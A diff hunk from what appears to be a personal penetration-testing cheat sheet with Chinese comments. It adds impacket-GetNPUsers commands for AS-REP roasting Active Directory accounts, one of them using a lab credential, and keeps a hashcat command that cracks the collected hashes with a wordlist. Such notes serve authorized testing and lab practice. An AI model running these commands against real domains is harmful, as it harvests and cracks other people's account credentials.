@@ -1798,10 +1798,22 @@ Find-DomainUserLocation
 
 impacket-GetNPUsers $DOMAIN/ -usersfile valid-users.txt -dc-ip $IP -no-pass
 impacket-GetNPUsers $DOMAIN/$USER -dc-ip $IP -no-pass
+impacket-GetNPUsers $DOMAIN/$USER:$PASS -dc-ip $IP 
+impacket-GetNPUsers $DOMAIN/$USER:$PASS -dc-ip $IP > asrep.txt
 impacket-GetNPUsers $DOMAIN/ -usersfile valid-users.txt -dc-ip $IP -no-pass > asrep.txt
 
+！！！ 以上只是查询 as-rep 的用户， 以下才是重点
+
+impacket-GetNPUsers thm.corp/AUTOMATE:Passw0rd1 -dc-ip $DC_IP -request  -outputfile asrep_hash.txt
+# 单用户查询，带凭证
+```
+# 用账号密码认证 + 用户列表，输出到文件
+impacket-GetNPUsers thm.corp/AUTOMATE:Passw0rd1 -usersfile valid-users.txt -dc-ip $DC_IP > asrep.txt
+```
+
+
 impacket-GetNPUsers $DOMAIN/ -dc-ip $IP                   #寻找 AS-REP vulnerable users
-impacket-GetNPUsers -dc-ip $IP-request -outputfile hashes.asreproast $DOMAIN/$USER           #已经有一个域账号时
+impacket-GetNPUsers -dc-ip $IP -request -outputfile hashes.asreproast $DOMAIN/$USER           #已经有一个域账号时
 impacket-GetNPUsers $DOMAIN/ -dc-ip <DC_IP>
 sudo hashcat -m 18200 hashes.asreproast /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule --force
 
